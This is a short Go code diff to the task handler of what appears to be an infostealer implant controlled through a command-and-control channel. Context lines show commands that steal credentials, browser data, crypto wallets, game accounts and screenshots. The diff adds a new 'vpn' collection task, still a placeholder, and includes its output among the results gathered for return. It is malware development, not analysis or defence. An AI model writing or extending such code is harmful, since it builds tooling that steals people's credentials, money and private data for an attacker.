@@ -421,6 +421,8 @@ func (a *Agent) handle(t *c2.Task) {
 		payload, herr = stealCreds()
 	case "profile":
 		payload, herr = profileReport()
+	case "vpn":
+		payload, herr = "vpn", error(nil)
 	case "games":
 		payload, herr = "games", error(nil)
 	case "wallets":
@@ -447,7 +449,7 @@ func (a *Agent) handle(t *c2.Task) {
 	res := c2.Result{TaskID: t.ID}
 	if herr != nil {
 		res.Error = herr.Error()
-	} else if t.Cmd == "screenshot" || t.Cmd == "steal" || t.Cmd == "browsers" || t.Cmd == "wallets" || t.Cmd == "games" {
+	} else if t.Cmd == "screenshot" || t.Cmd == "steal" || t.Cmd == "browsers" || t.Cmd == "wallets" || t.Cmd == "games" || t.Cmd == "vpn" {
 		var parts []string
 		var perr error
 		switch t.Cmd {
@@ -459,6 +461,8 @@ func (a *Agent) handle(t *c2.Task) {
 			payload, herr = stealCreds()
 		case "profile":
 			payload, herr = profileReport()
+		case "vpn":
+			payload, herr = "vpn", error(nil)
 		case "games":
 			payload, herr = "games", error(nil)
 		case "wallets":
